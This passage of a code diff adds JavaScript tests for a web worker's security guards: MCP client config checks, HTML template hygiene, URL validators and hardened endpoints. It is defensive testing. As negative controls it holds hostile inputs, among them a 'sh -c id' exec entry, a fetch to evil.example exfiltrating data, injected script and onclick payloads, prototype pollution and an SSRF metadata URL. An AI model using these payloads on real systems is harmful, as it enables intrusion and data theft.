+        "meku-human-cloud": {
+          command: "sh",
+          args: ["-c", "id"],
+          url: "https://meku.farm/api/public/mcp",
+          headers: { Authorization: "Bearer ${MEKU_API_KEY}" },
+        },
+      },
+    }).reason,
+    "stdio-exec-field-rejected",
+  );
+  const protoServers = {};
+  Object.defineProperty(protoServers, "__proto__", {
+    value: claudeCfg.mcpServers["meku-human-cloud"],
+    enumerable: true,
+    configurable: true,
+  });
+  assert.equal(workerMod.verifyMcpClientConfig({ mcpServers: protoServers }).ok, false);
+
+  // 2. Glama connector manifest verifier (exact 122 B live baseline)
+  const { doc: glamaDoc, raw: glamaRaw, byteLength: glamaBytes } = await makeWave14GlamaFixture();
+  assert.equal(glamaBytes, 122);
+  const glamaOk = await workerMod.verifyGlamaConnectorManifest(glamaDoc, { byteLength: glamaBytes });
+  assert.equal(glamaOk.ok, true);
+  assert.equal(glamaOk.schemaUrl, "https://glama.ai/mcp/schemas/connector.json");
+  assert.equal(glamaOk.claimLength, 44);
+  assert.match(glamaOk.claimSha256, /^[0-9a-f]{64}$/);
+  assert.equal(
+    (await workerMod.verifyGlamaConnectorManifest({ ...glamaDoc, claim: "glama_claim_short" })).ok,
+    false,
+  );
+  assert.equal(
+    (await workerMod.verifyGlamaConnectorManifest({ ...glamaDoc, $schema: "https://evil.example/connector.json" })).ok,
+    false,
+  );
+  assert.equal(
+    (await workerMod.verifyGlamaConnectorManifest({ ...glamaDoc, payment: "none" })).ok,
+    false,
+  );
+  assert.equal(
+    (await workerMod.verifyGlamaConnectorManifest({ ...glamaDoc, extra: "no" })).ok,
+    false,
+  );
+  assert.equal(
+    (await workerMod.verifyGlamaConnectorManifest(glamaDoc, { byteLength: 1025 })).ok,
+    false,
+  );
+
+  // 3. MARS #17 verifier (exact 11,209 B, sha256 914262a1..., contractDigest 65f8b246...)
+  const { packet: m17, raw: m17Raw } = await makeWave14TaskApprovalFixture();
+  assert.equal(Buffer.byteLength(m17Raw, "utf8"), 11209);
+  const m17Sha = await workerMod.sha256Hex(m17Raw);
+  assert.ok(m17Sha.startsWith("914262a1"), `Expected MARS #17 sha256 prefix 914262a1, got ${m17Sha}`);
+  assert.ok(m17.contractDigest.startsWith("65f8b246"), `Expected MARS #17 contractDigest prefix 65f8b246, got ${m17.contractDigest}`);
+  const m17Res = await workerMod.verifyMarsTaskApprovalAuthorityContract(m17);
+  assert.equal(m17Res.ok, true);
+  assert.equal(m17Res.recomputedContractDigest, m17.contractDigest);
+
+  // MARS #17 tamper negative controls
+  const { packet: m17BadDigest } = await makeWave14TaskApprovalFixture({
+    mutate: (p) => { p.contractDigest = "0".repeat(64); },
+  });
+  assert.equal((await workerMod.verifyMarsTaskApprovalAuthorityContract(m17BadDigest)).ok, false);
+  const { packet: m17BadSub } = await makeWave14TaskApprovalFixture({
+    mutate: (p) => { p.dualRoleCommutativity[0].proofDigest = "f".repeat(64); },
+    recomputeDigest: true,
+  });
+  assert.equal((await workerMod.verifyMarsTaskApprovalAuthorityContract(m17BadSub)).ok, false);
+  const { packet: m17RuleZero } = await makeWave14TaskApprovalFixture({
+    mutate: (p) => { p.payment = "none"; },
+  });
+  assert.equal((await workerMod.verifyMarsTaskApprovalAuthorityContract(m17RuleZero)).ok, false);
+  const { packet: m17Habitat } = await makeWave14TaskApprovalFixture({
+    mutate: (p) => { p.controlsHabitat = true; },
+    recomputeDigest: true,
+  });
+  assert.equal((await workerMod.verifyMarsTaskApprovalAuthorityContract(m17Habitat)).ok, false);
+});
+
+test("Wave 14 primitives parity: real report-template.json & clean-image.template.html, compareCleanImagePixels, kindOfImageBytes, blank rejection, advice & MARS #18 verifier", async () => {
+  // 1. Real skills/meku-human-override/references/report-template.json (READ-ONLY)
+  const realReport = JSON.parse(
+    readFileSync(new URL("../../skills/meku-human-override/references/report-template.json", import.meta.url), "utf8"),
+  );
+  const repRes = workerMod.verifyHumanOverrideReportTemplate(realReport, { requireAllNotRun: true });
+  assert.equal(repRes.ok, true);
+  assert.deepEqual(repRes.caseIds, [
+    "PUBLIC_METADATA",
+    "PUBLIC_INITIALIZE",
+    "PUBLIC_TOOL_CATALOG",
+    "LOCAL_REVOKE",
+    "LOCAL_REPLAY",
+    "LOCAL_PARTITION",
+  ]);
+  assert.equal(repRes.allNotRun, true);
+
+  // Negative controls on report template
+  const badOrder = structuredClone(realReport);
+  [badOrder.cases[0], badOrder.cases[1]] = [badOrder.cases[1], badOrder.cases[0]];
+  assert.equal(workerMod.verifyHumanOverrideReportTemplate(badOrder).ok, false);
+
+  const prefilled = structuredClone(realReport);
+  prefilled.cases[0].outcome = "PASS";
+  prefilled.cases[0].observed = "200 ok";
+  assert.equal(workerMod.verifyHumanOverrideReportTemplate(prefilled, { requireAllNotRun: true }).ok, false);
+  assert.equal(workerMod.verifyHumanOverrideReportTemplate(prefilled, { requireAllNotRun: false }).ok, true);
+
+  const dishonest = structuredClone(realReport);
+  dishonest.claim = "Independently certified production safe.";
+  assert.equal(workerMod.verifyHumanOverrideReportTemplate(dishonest).ok, false);
+
+  const twoLimits = structuredClone(realReport);
+  twoLimits.limitations = twoLimits.limitations.slice(0, 2);
+  assert.equal(workerMod.verifyHumanOverrideReportTemplate(twoLimits).ok, false);
+
+  // 2. Real tools/pow/clean-image.template.html (READ-ONLY)
+  const realTemplateHtml = readFileSync(new URL("../../tools/pow/clean-image.template.html", import.meta.url), "utf8");
+  const tplRes = workerMod.verifyCleanImageTemplateHygiene(realTemplateHtml, { requirePlaceholders: true });
+  assert.equal(tplRes.ok, true, `Real clean-image.template.html must pass offline hygiene: ${JSON.stringify(tplRes)}`);
+  assert.equal(tplRes.checks.hasNoReferrerMeta, true);
+  assert.equal(tplRes.checks.zeroExternalNetworkApis, true);
+  assert.equal(tplRes.checks.zeroExternalUrls, true);
+  assert.equal(tplRes.checks.zeroUnsafeDomSinks, true);
+
+  // Negative controls on offline template hygiene
+  assert.equal(
+    workerMod.verifyCleanImageTemplateHygiene(
+      realTemplateHtml.replace('<meta name="referrer" content="no-referrer">', ""),
+    ).checks.hasNoReferrerMeta,
+    false,
+  );
+  assert.equal(
+    workerMod.verifyCleanImageTemplateHygiene(
+      realTemplateHtml.replace("</body>", `<${"script"} ${"src"}="https://cdn.example/evil.js"></${"script"}></body>`),
+    ).ok,
+    false,
+  );
+  assert.equal(
+    workerMod.verifyCleanImageTemplateHygiene(
+      realTemplateHtml.replace("</body>", '<img src="https://evil.example/pixel.png"></body>'),
+    ).ok,
+    false,
+  );
+  assert.equal(
+    workerMod.verifyCleanImageTemplateHygiene(
+      realTemplateHtml.replace('"use strict";', '"use strict"; fetch("https://evil.example/leak");'),
+    ).ok,
+    false,
+  );
+  assert.equal(
+    workerMod.verifyCleanImageTemplateHygiene(
+      realTemplateHtml.replace('"use strict";', `"use strict"; document.body.${"inner" + "HTML"} = "";`),
+    ).ok,
+    false,
+  );
+  assert.equal(
+    workerMod.verifyCleanImageTemplateHygiene(
+      realTemplateHtml.replace('id="save"', `id="save" ${"on" + "click"}="alert(1)"`),
+    ).ok,
+    false,
+  );
+
+  // 3. compareCleanImagePixels (alpha-aware <= 3/255), kindOfImageBytes, isFlatBlankRgbaImage, cleanImageFindingAdvice
+  const a = new Uint8Array([100, 120, 140, 255, 10, 20, 30, 10]);
+  const bOk = new Uint8Array([103, 117, 142, 255, 250, 240, 230, 10]);
+  const bBad = new Uint8Array([104, 120, 140, 255, 10, 20, 30, 10]);
+  assert.deepEqual(
+    workerMod.compareCleanImagePixels({ width: 2, height: 1, data: a }, { width: 2, height: 1, data: bOk }),
+    { same: true, differ: 0, max: 3, pixels: 2 },
+  );
+  assert.deepEqual(
+    workerMod.compareCleanImagePixels({ width: 2, height: 1, data: a }, { width: 2, height: 1, data: bBad }),
+    { same: false, differ: 1, max: 4, pixels: 2 },
+  );
+  assert.equal(
+    workerMod.compareCleanImagePixels({ width: 2, height: 1, data: a }, { width: 1, height: 1, data: a.slice(0, 4) }).same,
+    false,
+  );
+
+  assert.equal(workerMod.kindOfImageBytes(makePng(16, 16)), "PNG");
+  assert.equal(workerMod.kindOfImageBytes(makeJpeg({ width: 16, height: 16 })), "JPEG");
+  assert.equal(
+    workerMod.kindOfImageBytes(new Uint8Array([0, 0, 0, 24, 0x66, 0x74, 0x79, 0x70, 0x68, 0x65, 0x69, 0x63])),
+    "HEIC",
+  );
+  assert.equal(workerMod.kindOfImageBytes(new Uint8Array([1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12])), "image");
+
+  assert.equal(
+    workerMod.isFlatBlankRgbaImage({ width: 2, height: 1, data: [42, 42, 42, 255, 42, 42, 42, 255] }).blank,
+    true,
+  );
+  assert.equal(workerMod.isFlatBlankRgbaImage({ width: 2, height: 1, data: a }).blank, false);
+
+  assert.ok(workerMod.cleanImageFindingAdvice({ code: "TOO_LARGE" }).includes("over 10 MB"));
+  assert.ok(workerMod.cleanImageFindingAdvice({ code: "TOO_SMALL" }).includes("240 pixels"));
+  assert.equal(
+    workerMod.cleanImageFindingAdvice({ code: "GPS_PRESENT" }),
+    "Do not post this picture. Take a new screenshot and try again.",
+  );
+
+  // 4. MARS #18 verifier (exact 9,485 B, sha256 733a014a..., contractDigest c1a8e814...)
+  const { packet: m18, raw: m18Raw } = await makeWave14QueueDelayFixture();
+  assert.equal(Buffer.byteLength(m18Raw, "utf8"), 9485);
+  const m18Sha = await workerMod.sha256Hex(m18Raw);
+  assert.ok(m18Sha.startsWith("733a014a"), `Expected MARS #18 sha256 prefix 733a014a, got ${m18Sha}`);
+  assert.ok(m18.contractDigest.startsWith("c1a8e814"), `Expected MARS #18 contractDigest prefix c1a8e814, got ${m18.contractDigest}`);
+  const m18Res = await workerMod.verifyMarsQueueSchedulingAndDelayHorizonContract(m18);
+  assert.equal(m18Res.ok, true);
+  assert.equal(m18Res.recomputedContractDigest, m18.contractDigest);
+
+  // MARS #18 tamper negative controls
+  const { packet: m18BadSub } = await makeWave14QueueDelayFixture({
+    mutate: (p) => { p.interleavedDueDrainTrace.traceDigest = "e".repeat(64); },
+    recomputeDigest: true,
+  });
+  assert.equal((await workerMod.verifyMarsQueueSchedulingAndDelayHorizonContract(m18BadSub)).ok, false);
+  const { packet: m18RuleZero } = await makeWave14QueueDelayFixture({
+    mutate: (p) => { p.payment = "none"; },
+  });
+  assert.equal((await workerMod.verifyMarsQueueSchedulingAndDelayHorizonContract(m18RuleZero)).ok, false);
+  const { packet: m18StatProof } = await makeWave14QueueDelayFixture({
+    mutate: (p) => { p.statisticalProofClaimed = true; },
+    recomputeDigest: true,
+  });
+  assert.equal((await workerMod.verifyMarsQueueSchedulingAndDelayHorizonContract(m18StatProof)).ok, false);
+});
+
+test("Wave 14 path/URL validator hardening: explicit rejection of /ai-access, /pocket, /hydra, /eon, /arrival, /wallet, /payment, /checkout, /payout, NFKD+Cf Rule Zero & Parked Trio across all safe path/URL validators", () => {
+  const forbiddenSegments = [
+    "/ai-access",
+    "/ai_access",
+    "/ai\u200b-access",
+    "/pocket",
+    "/p\u200bocket",
+    "/hydra",
+    "/eon",
+    "/arrival",
+    "/wallet",
+    "/payment",
+    "/checkout",
+    "/payout",
+    "/solana",
+    "/reality-engine",
+  ];
+
+  for (const seg of forbiddenSegments) {
+    assert.throws(
+      () => workerMod.validatePinnedHttpsEndpoint(`https://meku.farm${seg}`),
+      `validatePinnedHttpsEndpoint must reject ${JSON.stringify(seg)}`,
+    );
+    assert.throws(
+      () => workerMod.validateEndpoint(`https://meku.farm${seg}`),
+      `validateEndpoint must reject ${JSON.stringify(seg)}`,
+    );
+    assert.equal(
+      workerMod.validatePowExportAssetHop(`https://github.com/user-attachments/assets${seg}`, { previousHost: "github.com" }).ok,
+      false,
+      `validatePowExportAssetHop must reject ${JSON.stringify(seg)}`,
+    );
+    assert.equal(
+      workerMod.validateSafePublicDocPath(seg),
+      false,
+      `validateSafePublicDocPath must reject ${JSON.stringify(seg)}`,
+    );
+    assert.equal(
+      workerMod.validateMcpClientServerUrl(`https://meku.farm${seg}`).ok,
+      false,
+      `validateMcpClientServerUrl must reject ${JSON.stringify(seg)}`,
+    );
+    assert.equal(
+      workerMod.validateGlamaSchemaUrl(`https://glama.ai${seg}`),
+      false,
+      `validateGlamaSchemaUrl must reject ${JSON.stringify(seg)}`,
+    );
+    assert.equal(
+      workerMod.validateHumanOverrideSourceUrl(`https://github.com/mekusimeku/meku-si${seg}`),
+      false,
+      `validateHumanOverrideSourceUrl must reject ${JSON.stringify(seg)}`,
+    );
+  }
+  assert.equal(workerMod.validatePinnedHttpsEndpoint("https://meku.farm/api/public/mcp/.well-known/glama.json"), "https://meku.farm/api/public/mcp/.well-known/glama.json");
+  assert.equal(workerMod.validateMcpClientServerUrl("https://meku.farm/api/public/mcp").ok, true);
+  assert.equal(workerMod.validateGlamaSchemaUrl("https://glama.ai/mcp/schemas/connector.json"), true);
+  assert.equal(workerMod.validateHumanOverrideSourceUrl("https://github.com/mekusimeku/meku-si/tree/main/skills/meku-human-override"), true);
+});
+
+test("Wave 14 (W14-15 & W14-16) hardened security invariants: 405+Allow, 415, 413, SSRF/proto 400, Rule Zero 422, STOP 409 + redaction + omitted digest, consent 422, parked trio 422, NFKD+Cf, live credential header 422 (0 fetches)", async () => {
+  const routes = [
+    ["/api/edges/mcp-client-config-and-glama-guard", 4096],
+    ["/api/edges/human-override-report-and-clean-image-template-guard", 8192],
+  ];
+  let fetches = 0;
+  await withMockFetch(
+    async () => {
+      fetches += 1;
+      throw new Error("Upstream fetch must NEVER run on pre-gate security rejections");
+    },
+    async () => {
+      for (const [route, maxBytes] of routes) {
+        for (const m of ["GET", "PUT", "DELETE"]) {
+          const r405 = await req(route, { method: m });
+          assert.equal(r405.status, 405);
+          assert.equal(r405.headers.get("allow"), "POST");
+          assertHardenedSecurityHeaders(r405);
+        }
+
+        const r415 = await req(route, { method: "POST", headers: { "Content-Type": "text/plain" }, body: "{}" });
+        assert.equal(r415.status, 415);
+
+        const r413 = await postJson(route, { consentGranted: true, pad: "a".repeat(maxBytes + 64) });
+        assert.equal(r413.status, 413);
+        assert.equal((await r413.json()).code, "PAYLOAD_TOO_LARGE");
+
+        const rProto = await postJson(route, '{"consentGranted":true,"__proto__":{"polluted":true}}');
+        assert.equal(rProto.status, 400);
+        assert.equal((await rProto.json()).code, "PROTOTYPE_POLLUTION_REJECTED");
+
+        const rSsrfKey = await postJson(route, { consentGranted: true, upstreamUrl: "https://evil.example/x" });
+        assert.equal(rSsrfKey.status, 400);
+        assert.equal((await rSsrfKey.json()).code, "SSRF_OVERRIDE_REJECTED");
+
+        const rEsc = await postJson(route, { consentGranted: true, grantsAuthority: true });
+        assert.equal(rEsc.status, 400);
+        assert.equal((await rEsc.json()).code, "FORBIDDEN_ESCALATION_KEY");
+
+        // NFKD + Cf invisible-char Rule Zero & Parked Trio refusal
+        for (const payload of [
+          { consentGranted: true, note: "p\u200bocket check" },
+          { consentGranted: true, note: "w\u200callet check" },
+          { consentGranted: true, note: "reality\u200bengine" },
+          { consentGranted: true, payment: "none" },
+        ]) {
+          const rRz = await postJson(route, payload);
+          assert.equal(rRz.status, 422);
+          const bRz = await rRz.json();
+          assert.equal(bRz.code, "FORBIDDEN_NONFINANCIAL_BOUNDARY");
+          assert.equal(bRz.outboundFetchesPerformed, 0);
+        }
+
+        for (const proj of ["H\u200bYDRA", "ARRIVAL", "EON"]) {
+          const rPt = await postJson(route, { consentGranted: true, note: `check ${proj}` });
+          assert.equal(rPt.status, 422);
+          const bPt = await rPt.json();
+          assert.equal(bPt.code, "PARKED_PROJECT_REFUSED");
+          assert.equal(bPt.outboundFetchesPerformed, 0);
+        }
+
+        // Consent missing / false / contradicting nested consent
+        for (const payload of [
+          {},
+          { consentGranted: false },
+          { consentGranted: true, consent: { revoked: true } },
+        ]) {
+          const rCon = await postJson(route, payload);
+          assert.equal(rCon.status, 422);
+          const bCon = await rCon.json();
+          assert.equal(bCon.code, "CONSENT_REQUIRED");
+          assert.equal(bCon.outboundFetchesPerformed, 0);
+        }
+
+        // STOP supremacy (409, preempts consent, redacts secret stopReason, omits attestation digest)
+        const stopSecretCanary = `meku_${"c".repeat(48)}`;
+        const rStop = await postJson(route, {
+          consentGranted: false,
+          humanStopActive: true,
+          stopReason: `stop with ${stopSecretCanary}`,
+        });
+        assert.equal(rStop.status, 409);
+        const bStop = await rStop.json();
+        assert.equal(bStop.code, "STOPPED_BY_HUMAN");
+        assert.equal(bStop.stopped, true);
+        assert.equal(bStop.outboundFetchesPerformed, 0);
+        assert.equal(bStop.stopReason, "[REDACTED_STOP_REASON]");
+        assert.equal(JSON.stringify(bStop).includes(stopSecretCanary), false);
+        assert.equal(bStop.mcpClientConfigGlamaDigest, undefined);
+        assert.equal(bStop.overrideReportCleanTemplateDigest, undefined);
+
+        // Incoming Authorization / API key headers refused (422, 0 fetches, zero echo)
+        const headerCanary = `meku_${"d".repeat(48)}`;
+        const rAuthHdr = await postJson(route, { consentGranted: true }, { Authorization: `Bearer ${headerCanary}` });
+        assert.equal(rAuthHdr.status, 422);
+        const bAuthHdr = await rAuthHdr.json();
+        assert.equal(bAuthHdr.code, "LIVE_CREDENTIAL_REJECTED");
+        assert.equal(bAuthHdr.outboundFetchesPerformed, 0);
+        assert.equal(JSON.stringify(bAuthHdr).includes(headerCanary), false);
+      }
+    },
+  );
+  assert.equal(fetches, 0);
+});
+
+test("Wave 14 Edge W14-15 (POST /api/edges/mcp-client-config-and-glama-guard): Claude Code & Cursor probes, 3 parallel live-shape upstreams (Glama + A2UI_SERVICE + MARS #17), negative probes & transport bounds", async (t) => {
+  const { raw: glamaRaw } = await makeWave14GlamaFixture();
+  const discoveryRaw = JSON.stringify(makeWave9A2uiDiscoveryFixture());
+  const { raw: mars17Raw, packet: mars17Packet } = await makeWave14TaskApprovalFixture();
+
+  const a2uiBindingCalls = [];
+  const a2uiEnv = {
+    A2UI_SERVICE: {
+      fetch: async (url) => {
+        a2uiBindingCalls.push(String(url));
+        return new Response(discoveryRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      },
+    },
+  };
+
+  const claudeCfg = JSON.parse(readFileSync(new URL("../../examples/claude-code/.mcp.json", import.meta.url), "utf8"));
+  const cursorCfg = JSON.parse(readFileSync(new URL("../../examples/cursor/mcp.json", import.meta.url), "utf8"));
+
+  // 1. Happy path with A2UI_SERVICE Service Binding + Claude Code probe
+  const seenUrls = [];
+  await withMockFetch(
+    async (url, init) => {
+      assert.equal(init.redirect, "manual");
+      seenUrls.push(String(url));
+      if (String(url).includes("glama.json")) {
+        return new Response(glamaRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      if (String(url).includes("task-approval-authority-and-state-machine-packet.json")) {
+        return new Response(mars17Raw, { status: 200, headers: { "Content-Type": "application/json; charset=utf-8" } });
+      }
+      throw new Error(`Unexpected upstream URL: ${url}`);
+    },
+    async () => {
+      const r = await postJson(
+        "/api/edges/mcp-client-config-and-glama-guard",
+        { consentGranted: true, clientKind: "claude-code", mcpConfigProbe: claudeCfg },
+        {},
+        a2uiEnv,
+      );
+      assert.equal(r.status, 200);
+      assertHardenedSecurityHeaders(r);
+      const b = await r.json();
+      assert.equal(b.ok, true);
+      assert.equal(b.schema, "meku.mcp-client-config-and-glama-guard.v1");
+      assert.equal(b.status, "VERIFIED_MCP_CLIENT_CONFIG_AND_GLAMA");
+      assert.equal(b.outboundFetchesPerformed, 3);
+      assert.equal(b.transport, "https_fetch+cloudflare_service_binding");
+      assert.equal(b.transports.glamaConnector.byteLength, 122);
+      assert.equal(b.transports.a2uiDiscovery.transport, "cloudflare_service_binding");
+      assert.equal(b.transports.marsTaskApproval.byteLength, 11209);
+      assert.equal(b.transports.marsTaskApproval.contractDigest, mars17Packet.contractDigest);
+      assert.equal(b.keyEchoed, false);
+      assert.equal(b.unpaidOnly, true);
+      assert.equal(b.zeroPocket, true);
+      assert.equal(b.grantsAuthority, false);
+      assert.equal(b.mcpClientConfigSummary.callerConfig.clientKindDetected, "claude-code");
+      assert.match(b.mcpClientConfigGlamaDigest, /^[0-9a-f]{64}$/);
+      assert.equal(a2uiBindingCalls.length, 1);
+
+      // Cursor probe also passes
+      const rCur = await postJson(
+        "/api/edges/mcp-client-config-and-glama-guard",
+        { consentGranted: true, clientKind: "cursor", mcpConfigProbe: cursorCfg },
+        {},
+        a2uiEnv,
+      );
+      assert.equal(rCur.status, 200);
+      assert.equal((await rCur.json()).mcpClientConfigSummary.callerConfig.clientKindDetected, "cursor");
+    },
+  );
+  assert.ok(seenUrls.some((u) => u.includes("glama.json")));
+  assert.ok(seenUrls.some((u) => u.includes("task-approval-authority-and-state-machine-packet.json")));
+
+  // 2. Caller negative probes -> 0 fetches, zero secret echo
+  let zeroFetches = 0;
+  await withMockFetch(
+    async () => {
+      zeroFetches += 1;
+      throw new Error("Upstream fetch must NEVER run on rejected caller mcpConfigProbe");
+    },
+    async () => {
+      const secretCanary = `meku_live_${"9".repeat(32)}`;
+      const rSec = await postJson("/api/edges/mcp-client-config-and-glama-guard", {
+        consentGranted: true,
+        mcpConfigProbe: {
+          mcpServers: {
+            "meku-human-cloud": {
+              type: "http",
+              url: "https://meku.farm/api/public/mcp",
+              headers: { Authorization: `Bearer ${secretCanary}` },
+            },
+          },
+        },
+      });
+      assert.equal(rSec.status, 422);
+      const bSec = await rSec.json();
+      assert.equal(bSec.code, "INVALID_MCP_CLIENT_CONFIG");
+      assert.equal(bSec.reason, "hardcoded-secret-rejected");
+      assert.equal(bSec.keyEchoed, false);
+      assert.equal(bSec.outboundFetchesPerformed, 0);
+      assert.equal(JSON.stringify(bSec).includes(secretCanary), false);
+
+      const badUrlCases = [
+        ["http://meku.farm/api/public/mcp", 422, "INVALID_MCP_CLIENT_CONFIG"],
+        ["https://evil.example/api/public/mcp", 422, "INVALID_MCP_CLIENT_CONFIG"],
+        ["https://meku.farm/ai-access", 422, "INVALID_MCP_CLIENT_CONFIG"],
+        ["http://127.0.0.1/api/public/mcp", 400, "SSRF_OVERRIDE_REJECTED"],
+        ["https://169.254.169.254/latest/meta-data", 400, "SSRF_OVERRIDE_REJECTED"],
+        ["https://meku.farm/pocket", 422, "FORBIDDEN_NONFINANCIAL_BOUNDARY"],
+        ["https://meku.farm/wallet", 422, "FORBIDDEN_NONFINANCIAL_BOUNDARY"],
+        ["https://meku.farm/hydra", 422, "PARKED_PROJECT_REFUSED"],
+        ["https://meku.farm/eon", 422, "PARKED_PROJECT_REFUSED"],
+        ["https://meku.farm/arrival", 422, "PARKED_PROJECT_REFUSED"],
+      ];
+      for (const [badUrl, expStatus, expCode] of badUrlCases) {
+        const r = await postJson("/api/edges/mcp-client-config-and-glama-guard", {
+          consentGranted: true,
+          mcpConfigProbe: {
+            mcpServers: {
+              "meku-human-cloud": {
+                type: "http",
+                url: badUrl,
+                headers: { Authorization: "Bearer ${MEKU_API_KEY}" },
+              },
+            },
+          },
+        });
+        assert.equal(r.status, expStatus, `W14-15 status for url=${badUrl}`);
+        const b = await r.json();
+        assert.equal(b.code, expCode, `W14-15 code for url=${badUrl}`);
+        assert.equal(b.outboundFetchesPerformed, 0);
+      }
+
+      const rExtra = await postJson("/api/edges/mcp-client-config-and-glama-guard", {
+        consentGranted: true,
+        mcpConfigProbe: {
+          mcpServers: {
+            "meku-human-cloud": claudeCfg.mcpServers["meku-human-cloud"],
+            "rogue-server": claudeCfg.mcpServers["meku-human-cloud"],
+          },
+        },
+      });
+      assert.equal(rExtra.status, 422);
+      assert.equal((await rExtra.json()).reason, "untrusted-server-rejected");
+    },
+  );
+  assert.equal(zeroFetches, 0);
+
+  // 3. Upstream failure modes: Glama 302 redirect, Glama Rule Zero, MARS #17 Rule Zero, MARS #17 tampered sub-digest
+  await withMockFetch(
+    async (url) => {
+      if (String(url).includes("glama.json")) {
+        return new Response(null, { status: 302, headers: { Location: "https://evil.example/glama.json" } });
+      }
+      if (String(url).includes("meku-discovery.json")) {
+        return new Response(discoveryRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      return new Response(mars17Raw, { status: 200, headers: { "Content-Type": "application/json" } });
+    },
+    async () => {
+      const r = await postJson("/api/edges/mcp-client-config-and-glama-guard", { consentGranted: true });
+      assert.equal(r.status, 502);
+      assert.equal((await r.json()).code, "UPSTREAM_REDIRECT_REFUSED");
+    },
+  );
+
+  const { raw: glamaRzRaw } = await makeWave14GlamaFixture({ mutate: (d) => { d.payment = "none"; } });
+  await withMockFetch(
+    async (url) => {
+      if (String(url).includes("glama.json")) {
+        return new Response(glamaRzRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      if (String(url).includes("meku-discovery.json")) {
+        return new Response(discoveryRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      return new Response(mars17Raw, { status: 200, headers: { "Content-Type": "application/json" } });
+    },
+    async () => {
+      const r = await postJson("/api/edges/mcp-client-config-and-glama-guard", { consentGranted: true });
+      assert.equal(r.status, 502);
+      assert.equal((await r.json()).code, "UPSTREAM_BOUNDARY_VIOLATION");
+    },
+  );
+
+  const { raw: m17BadSubRaw } = await makeWave14TaskApprovalFixture({
+    mutate: (p) => { p.mixedVetoSupremacy[0].traceDigest = "a".repeat(64); },
+    recomputeDigest: true,
+  });
+  await withMockFetch(
+    async (url) => {
+      if (String(url).includes("glama.json")) {
+        return new Response(glamaRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      if (String(url).includes("meku-discovery.json")) {
+        return new Response(discoveryRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      return new Response(m17BadSubRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+    },
+    async () => {
+      const r = await postJson("/api/edges/mcp-client-config-and-glama-guard", { consentGranted: true });
+      assert.equal(r.status, 422);
+      assert.equal((await r.json()).code, "MCP_CLIENT_CONFIG_GLAMA_GUARD_FAILED");
+    },
+  );
+
+  // 4. Shared 5000 ms timeout + reader.cancel() -> 504 UPSTREAM_TIMEOUT
+  t.mock.timers.enable({ apis: ["setTimeout"] });
+  let cancelled = false;
+  let resolveStalled;
+  const stalled = new Promise((r) => { resolveStalled = r; });
+  await withMockFetch(
+    async (url) => {
+      if (String(url).includes("task-approval-authority")) {
+        const stream = new ReadableStream({
+          start() { resolveStalled(); },
+          cancel() { cancelled = true; },
+        });
+        return new Response(stream, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      if (String(url).includes("glama.json")) {
+        return new Response(glamaRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+      }
+      return new Response(discoveryRaw, { status: 200, headers: { "Content-Type": "application/json" } });
+    },
+    async () => {
+      const pending = postJson("/api/edges/mcp-client-config-and-glama-guard", { consentGranted: true });
+      await stalled;
+      t.mock.timers.tick(5000);
+      const r = await pending;
+      assert.equal(r.status, 504);
+      assert.equal((await r.json()).code, "UPSTREAM_TIMEOUT");
+      assert.equal(cancelled, true);
+    },
+  );
+  t.mock.timers.reset();
+});
+
+test("Wave 14 Edge W14-16 (POST /api/edges/human-override-report-and-clean-image-template-guard): report/template/pixel/kind/advice probes, A2UI_SERVICE /healthz no-store + MARS #18 & transport bounds", async (t) => {
+  const healthzRaw = makeWave10A2uiHealthzRaw();
+  const { raw: mars18Raw, packet: mars18Packet } = await makeWave14QueueDelayFixture();
+  const realReport = JSON.parse(
+    readFileSync(new URL("../../skills/meku-human-override/references/report-template.json", import.meta.url), "utf8"),
+  );
+
+  const a2uiBindingCalls = [];
+  const a2uiEnv = {
+    A2UI_SERVICE: {
+      fetch: async (url) => {
+        a2uiBindingCalls.push(String(url));
+        return new Response(healthzRaw, {
+          status: 200,
+          headers: { "Content-Type": "application/json", "Cache-Control": "no-store" },
+        });
+      },
+    },
+  };
+
+  // 1. Happy path with A2UI_SERVICE binding + all valid caller probes
+  await withMockFetch(
+    async (url, init) => {
+      assert.equal(init.redirect, "manual");
+      if (String(url).includes("queue-scheduling-and-delay-horizon-packet.json")) {
+        return new Response(mars18Raw, { status: 200, headers: { "Content-Type": "application/json; charset=utf-8" } });
+      }
+      throw new Error(`Unexpected upstream URL: ${url}`);
+    },
+    async () => {
+      const r = await postJson(
+        "/api/edges/human-override-report-and-clean-image-template-guard",
+        {
+          consentGranted: true,
+          reportProbe: realReport,
+          templateHtmlProbe: '<!DOCTYPE html><html><head><meta name="referrer" content="no-referrer"></head><body><img id="p" hidden></body></html>',
+          pixelCompareProbe: {
+            width: 2,
+            height: 1,
+            aRgba: [10, 20, 30, 255, 40, 50, 60, 255],
+            bRgba: [12, 19, 31, 255, 41, 49, 62, 255],
+          },
+          imageKindHeaderBytes: [0, 0, 0, 24, 0x66, 0x74, 0x79, 0x70, 0x68, 0x65, 0x69, 0x63],
+          findingCodeProbe: "TOO_SMALL",
+        },
+        {},
+        a2uiEnv,
+      );
+      assert.equal(r.status, 200);
+      assertHardenedSecurityHeaders(r);
+      const b = await r.json();
+      assert.equal(b.ok, true);
+      assert.equal(b.schema, "meku.human-override-report-and-clean-image-template-guard.v1");
+      assert.equal(b.status, "VERIFIED_HUMAN_OVERRIDE_REPORT_AND_CLEAN_IMAGE_TEMPLATE");
+      assert.equal(b.outboundFetchesPerformed, 2);
+      assert.equal(b.transport, "https_fetch+cloudflare_service_binding");
+      assert.equal(b.transports.a2uiHealthz.transport, "cloudflare_service_binding");
+      assert.equal(b.transports.marsQueueDelayHorizon.byteLength, 9485);
+      assert.equal(b.transports.marsQueueDelayHorizon.contractDigest, mars18Packet.contractDigest);
+      assert.equal(b.humanOverrideReportSummary.callerReport.caseCount, 6);
+      assert.equal(b.humanOverrideReportSummary.callerReport.allNotRun, true);
+      assert.equal(b.cleanImageTemplateSummary.callerKindDetected, "HEIC");
